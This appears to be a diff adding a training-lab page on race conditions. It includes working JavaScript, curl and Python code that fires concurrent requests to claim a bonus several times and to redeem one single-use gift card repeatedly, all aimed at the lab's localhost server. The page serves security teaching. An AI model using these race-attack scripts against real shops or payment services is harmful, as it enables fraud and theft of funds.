@@ -1,0 +1,308 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Level 8 - Race Condition</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body { font-family: monospace; background: #0d0d0d; color: #e0e0e0; }
+    header { background: #111; border-bottom: 1px solid #333; padding: 12px 24px; display: flex; justify-content: space-between; }
+    header a { color: #00ff88; text-decoration: none; font-size: 0.85rem; }
+    .container { max-width: 900px; margin: 0 auto; padding: 24px 16px; }
+    h2 { color: #00ff88; margin-bottom: 8px; }
+    .subtitle { color: #666; margin-bottom: 24px; font-size: 0.85rem; }
+    .panel { background: #1a1a1a; border: 1px solid #333; border-radius: 6px; padding: 20px; margin-bottom: 16px; }
+    .panel h3 { color: #fff; margin-bottom: 12px; font-size: 0.95rem; }
+    label { display: block; margin-bottom: 4px; color: #aaa; font-size: 0.82rem; }
+    input, select, textarea { width: 100%; background: #111; border: 1px solid #333; color: #fff; padding: 8px; border-radius: 4px; margin-bottom: 12px; font-family: monospace; font-size: 0.9rem; }
+    .btn { background: #00ff88; color: #000; border: none; padding: 8px 18px; border-radius: 4px; cursor: pointer; font-family: monospace; font-weight: bold; }
+    .btn:hover { background: #00cc70; }
+    .btn-red { background: #ff4444; color: #fff; }
+    .btn-purple { background: #cc44ff; color: #fff; }
+    .console { background: #0a0a0a; border: 1px solid #222; border-radius: 4px; padding: 14px; font-size: 0.78rem; color: #aaa; white-space: pre-wrap; min-height: 80px; max-height: 300px; overflow-y: auto; margin-top: 12px; }
+    .hint { background: #111; border-left: 3px solid #ffaa00; padding: 10px 14px; margin-bottom: 16px; font-size: 0.82rem; color: #ffaa00; }
+    .flag { background: #001a0d; border: 1px solid #00ff88; border-radius: 4px; padding: 10px; color: #00ff88; font-weight: bold; margin-top: 8px; }
+    .grid2 { display: grid; grid-template-columns: 1fr 1fr; gap: 16px; }
+    .stat-grid { display: grid; grid-template-columns: repeat(auto-fit, minmax(140px, 1fr)); gap: 12px; margin-bottom: 12px; }
+    .stat-box { background: #111; border: 1px solid #333; border-radius: 4px; padding: 12px; text-align: center; }
+    .stat-box .val { font-size: 1.4rem; color: #00ff88; font-weight: bold; }
+    .stat-box .lbl { font-size: 0.75rem; color: #666; margin-top: 4px; }
+    .race-bar { height: 6px; background: #222; border-radius: 3px; margin-bottom: 12px; overflow: hidden; }
+    .race-bar-fill { height: 100%; background: #ff4444; width: 0%; transition: width 0.3s; }
+    .response-row { display: flex; justify-content: space-between; padding: 3px 0; border-bottom: 1px solid #1a1a1a; font-size: 0.78rem; }
+    .response-row .timing { color: #666; }
+    .response-row .status-ok { color: #00ff88; }
+    .response-row .status-err { color: #ff4444; }
+    .code-block { background: #0a0a0a; border: 1px solid #222; border-radius: 4px; padding: 12px; font-size: 0.78rem; color: #88ccff; white-space: pre-wrap; margin-bottom: 12px; }
+  </style>
+</head>
+<body>
+
+<header>
+  <span style="color:#00ff88; font-weight:bold;">Level 8 — Race Condition</span>
+  <a href="index.html">← Lab Home</a>
+</header>
+
+<div class="container">
+  <h2>Level 8 — Race Condition</h2>
+  <p class="subtitle">Exploit time-of-check to time-of-use (TOCTOU) flaws by firing concurrent requests simultaneously.</p>
+
+  <div class="hint">
+    Check-before-act without a transaction. Two requests can both pass the check before either updates the flag.
+    The server reads "bonusClaimed = false", both pass — then both write the bonus. Classic race condition.
+  </div>
+
+  <!-- Status Panel -->
+  <div class="panel">
+    <h3>Account Status</h3>
+    <div class="stat-grid" id="stat-grid">
+      <div class="stat-box"><div class="val" id="stat-wallet">—</div><div class="lbl">Wallet ($)</div></div>
+      <div class="stat-box"><div class="val" id="stat-claimed">—</div><div class="lbl">Bonus Claimed</div></div>
+      <div class="stat-box"><div class="val" id="stat-count">—</div><div class="lbl">Bonus Count</div></div>
+      <div class="stat-box"><div class="val" id="stat-flag" style="font-size:0.7rem; word-break:break-all;">—</div><div class="lbl">Flag</div></div>
+    </div>
+    <button class="btn" onclick="refreshStatus()">Refresh Status</button>
+    <div class="console" id="console-status">// Click to fetch status</div>
+  </div>
+
+  <!-- Single Claim -->
+  <div class="panel">
+    <h3>Single Claim (Normal)</h3>
+    <p style="color:#aaa; font-size:0.82rem; margin-bottom:12px;">POST /api/level8/claim-bonus — sends a single request. Will fail if already claimed.</p>
+    <button class="btn" onclick="singleClaim()">Claim Bonus (Single)</button>
+    <div class="console" id="console-single">// Single claim response</div>
+  </div>
+
+  <!-- Race Attack -->
+  <div class="panel">
+    <h3>Race Attack — Concurrent Requests</h3>
+    <p style="color:#aaa; font-size:0.82rem; margin-bottom:12px;">
+      Fires N requests simultaneously using Promise.all(). All requests are prepared first, then dispatched at once.
+      If the server has no atomic locking, multiple requests can all pass the "already claimed?" check before any write completes.
+    </p>
+    <div class="grid2">
+      <div>
+        <label>Number of concurrent requests (N):</label>
+        <input type="number" id="race-n" value="15" min="2" max="50" />
+      </div>
+      <div style="display:flex; align-items:flex-end; padding-bottom:12px;">
+        <button class="btn btn-red" onclick="launchRace()" style="width:100%;">Launch Race Attack</button>
+      </div>
+    </div>
+    <div class="race-bar"><div class="race-bar-fill" id="race-bar-fill"></div></div>
+    <div id="race-summary" style="font-size:0.8rem; color:#aaa; margin-bottom:8px;"></div>
+    <div class="console" id="console-race">// Race results will appear here</div>
+    <button class="btn" style="margin-top:10px;" onclick="refreshStatus()">Refresh Status After Race</button>
+  </div>
+
+  <!-- Gift Card Race -->
+  <div class="panel">
+    <h3>Gift Card Race — Concurrent Redemption</h3>
+    <p style="color:#aaa; font-size:0.82rem; margin-bottom:12px;">
+      Redeem the same gift card code 10 times concurrently. A single-use card should only apply once,
+      but a race condition may let it apply multiple times before the "used" flag is set.
+    </p>
+    <label>Gift Card Code:</label>
+    <input type="text" id="giftcard-code" placeholder="e.g. GIFT-RACE-001" value="GIFT-RACE-001" />
+    <button class="btn btn-red" onclick="raceRedeemCard()">Race Redeem (10 concurrent)</button>
+    <div class="console" id="console-giftcard">// Gift card race results</div>
+  </div>
+
+  <!-- Instructions Panel -->
+  <div class="panel">
+    <h3>Instructions &amp; curl / Python Examples</h3>
+    <button class="btn" onclick="loadInstructions()">Load Instructions from Server</button>
+    <div class="console" id="console-instructions">// GET /api/level8/instructions</div>
+
+    <p style="color:#aaa; font-size:0.82rem; margin: 12px 0 8px;">Quick reference — run these yourself:</p>
+    <div class="code-block"># curl: fire 15 concurrent claims
+TOKEN="your_jwt_here"
+for i in $(seq 1 15); do
+  curl -s -X POST http://localhost:3000/api/level8/claim-bonus \
+    -H "Authorization: Bearer $TOKEN" &
+done
+wait
+
+# Python with threading
+import threading, requests
+TOKEN = "your_jwt_here"
+headers = {"Authorization": f"Bearer {TOKEN}"}
+def claim(): print(requests.post("http://localhost:3000/api/level8/claim-bonus", headers=headers).json())
+threads = [threading.Thread(target=claim) for _ in range(15)]
+[t.start() for t in threads]
+[t.join() for t in threads]</div>
+  </div>
+
+</div>
+
+<script>
+  const token = localStorage.getItem('token');
+
+  function authHeaders() {
+    return { 'Authorization': `Bearer ${token}`, 'Content-Type': 'application/json' };
+  }
+
+  function safeJSON(text) {
+    try { return JSON.parse(text); } catch { return text; }
+  }
+
+  function log(id, text) {
+    document.getElementById(id).textContent = text;
+  }
+
+  // -------------------------------------------------------
+  // Status
+  // -------------------------------------------------------
+  async function refreshStatus() {
+    log('console-status', '[...] Fetching /api/level8/status ...');
+    try {
+      const res  = await fetch('/api/level8/status', { headers: authHeaders() });
+      const data = safeJSON(await res.text());
+
+      if (res.status === 401 || res.status === 403) {
+        log('console-status', '[401/403] Not authenticated. Please log in via Lab Home.');
+        return;
+      }
+
+      document.getElementById('stat-wallet').textContent  = typeof data.wallet  !== 'undefined' ? '$' + data.wallet  : '—';
+      document.getElementById('stat-claimed').textContent = typeof data.bonusClaimed !== 'undefined' ? String(data.bonusClaimed) : '—';
+      document.getElementById('stat-count').textContent   = typeof data.bonusClaimedCount !== 'undefined' ? data.bonusClaimedCount : '—';
+      document.getElementById('stat-flag').textContent    = data.flag || '(none yet)';
+      log('console-status', '[OK] ' + JSON.stringify(data, null, 2));
+    } catch (e) {
+      log('console-status', '[ERROR] ' + e.message);
+    }
+  }
+
+  // -------------------------------------------------------
+  // Single Claim
+  // -------------------------------------------------------
+  async function singleClaim() {
+    log('console-single', '[...] POST /api/level8/claim-bonus');
+    try {
+      const t0  = performance.now();
+      const res = await fetch('/api/level8/claim-bonus', { method: 'POST', headers: authHeaders() });
+      const ms  = (performance.now() - t0).toFixed(0);
+      const data = safeJSON(await res.text());
+      log('console-single', `[${res.status}] ${ms}ms\n` + JSON.stringify(data, null, 2));
+    } catch (e) {
+      log('console-single', '[ERROR] ' + e.message);
+    }
+  }
+
+  // -------------------------------------------------------
+  // Race Attack
+  // -------------------------------------------------------
+  async function launchRace() {
+    const n = parseInt(document.getElementById('race-n').value) || 15;
+    const fill = document.getElementById('race-bar-fill');
+    const summary = document.getElementById('race-summary');
+    const consoleEl = document.getElementById('console-race');
+
+    consoleEl.textContent = `[RACE] Preparing ${n} simultaneous requests...\n`;
+    summary.textContent = 'Firing...';
+    fill.style.width = '0%';
+
+    // Build all fetch promises at once, then resolve simultaneously
+    const start = performance.now();
+
+    const promises = Array.from({ length: n }, (_, i) => {
+      const t0 = performance.now();
+      return fetch('/api/level8/claim-bonus', { method: 'POST', headers: authHeaders() })
+        .then(async res => {
+          const ms   = (performance.now() - t0).toFixed(0);
+          const data = safeJSON(await res.text());
+          return { index: i + 1, status: res.status, ms, data };
+        })
+        .catch(e => ({ index: i + 1, status: 'ERR', ms: '?', data: e.message }));
+    });
+
+    const results = await Promise.all(promises);
+    const totalMs = (performance.now() - start).toFixed(0);
+
+    fill.style.width = '100%';
+
+    let successCount = 0;
+    let lines = `[RACE COMPLETE] ${n} requests fired in ${totalMs}ms\n${'─'.repeat(50)}\n`;
+
+    results.forEach(r => {
+      const ok = r.status === 200 || r.status === 201;
+      if (ok) successCount++;
+      const statusLabel = ok ? '[OK ]' : '[ERR]';
+      const dataStr = typeof r.data === 'object' ? JSON.stringify(r.data) : r.data;
+      lines += `Request ${String(r.index).padStart(2)} ${statusLabel} ${r.ms}ms — ${dataStr}\n`;
+    });
+
+    lines += `${'─'.repeat(50)}\n`;
+    lines += `Success: ${successCount}/${n} | If successCount > 1, race condition exploited!\n`;
+
+    if (successCount > 1) {
+      lines += `\n*** RACE CONDITION EXPLOITED! ${successCount} bonuses credited. ***\n`;
+    }
+
+    consoleEl.textContent = lines;
+    summary.textContent   = `Done: ${successCount} successful out of ${n}`;
+  }
+
+  // -------------------------------------------------------
+  // Gift Card Race
+  // -------------------------------------------------------
+  async function raceRedeemCard() {
+    const code = document.getElementById('giftcard-code').value.trim();
+    if (!code) { log('console-giftcard', '[ERROR] Gift card code is required.'); return; }
+
+    log('console-giftcard', `[RACE] Firing 10 concurrent redemption requests for code: ${code}\n`);
+
+    const promises = Array.from({ length: 10 }, (_, i) => {
+      const t0 = performance.now();
+      return fetch('/api/level8/redeem-card', {
+        method: 'POST',
+        headers: authHeaders(),
+        body: JSON.stringify({ code })
+      }).then(async res => {
+        const ms   = (performance.now() - t0).toFixed(0);
+        const data = safeJSON(await res.text());
+        return { index: i + 1, status: res.status, ms, data };
+      }).catch(e => ({ index: i + 1, status: 'ERR', ms: '?', data: e.message }));
+    });
+
+    const results = await Promise.all(promises);
+
+    let successCount = 0;
+    let lines = `[GIFT CARD RACE COMPLETE]\n${'─'.repeat(50)}\n`;
+
+    results.forEach(r => {
+      const ok = r.status === 200 || r.status === 201;
+      if (ok) successCount++;
+      const dataStr = typeof r.data === 'object' ? JSON.stringify(r.data) : r.data;
+      lines += `Request ${String(r.index).padStart(2)} [${r.status}] ${r.ms}ms — ${dataStr}\n`;
+    });
+
+    lines += `${'─'.repeat(50)}\n`;
+    lines += `${successCount}/10 redemptions succeeded.\n`;
+    if (successCount > 1) lines += `\n*** Race condition! Card applied ${successCount} times! ***\n`;
+
+    log('console-giftcard', lines);
+  }
+
+  // -------------------------------------------------------
+  // Instructions
+  // -------------------------------------------------------
+  async function loadInstructions() {
+    log('console-instructions', '[...] GET /api/level8/instructions');
+    try {
+      const res  = await fetch('/api/level8/instructions', { headers: authHeaders() });
+      const data = safeJSON(await res.text());
+      log('console-instructions', typeof data === 'object' ? JSON.stringify(data, null, 2) : data);
+    } catch (e) {
+      log('console-instructions', '[ERROR] ' + e.message);
+    }
+  }
+
+  // Auto-load status on page load
+  refreshStatus();
+</script>
+
+</body>
+</html>
